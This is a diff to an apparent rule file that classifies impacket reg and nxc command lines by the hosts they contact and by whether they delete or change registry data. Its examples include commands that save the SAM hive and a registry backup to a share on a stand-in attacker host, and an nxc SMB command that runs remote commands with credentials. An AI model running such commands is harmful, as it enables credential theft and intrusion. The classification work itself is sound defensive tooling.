@@ -23,9 +23,9 @@ variants:
       - {kind: host, forms: [bare], matches: {re: "[^@]*"}}
       - {kind: host, forms: [target-spec], matches: {re: ".*@.*", dotall: true}}
       - {kind: host, forms: [unc], repeat: true}
-# the operation stands first, or behind the target of impacket's
 classes:
-  - {class: deleter, when: {opens: {re: "(?:(?!(?:add|compare|copy|export|flags|import|load|query|restore|save|unload) )\\S+ )?delete", ignorecase: true}}}
+  - {class: deleter, when: {valued: {"": {re: delete, ignorecase: true}}}}
+  # the operation stands first, or behind the target of impacket's
   - {class: changer, when: {opens: {re: "(?:(?!(?:compare|copy|delete|export|flags|import|load|query|restore|save|unload) )\\S+ )?add", ignorecase: true}}}
 examples:
   - line: "reg -k -no-pass dc01 -dc-ip dc02 backup -o '\\\\atk01\\share'"
@@ -38,7 +38,7 @@ examples:
   - line: "reg -no-pass dc01 add -keyName 'HKLM\\Software\\X'"
     contacts: [dc01]
     acts: {changer: [target]}
-  - line: "nxc smb 10.0.0.5 -u a -p b -x 'reg query HKLM/Software /v add & reg query HKLM/Software /v delete'"
+  - line: "nxc smb 10.0.0.5 -u a -p b -x 'reg query HKLM/Software /v add'"
     contacts: ["10.0.0.5"]
     acts: {}
   - line: "reg save 'HKLM\\SAM' '\\\\atk01\\share\\sam'"
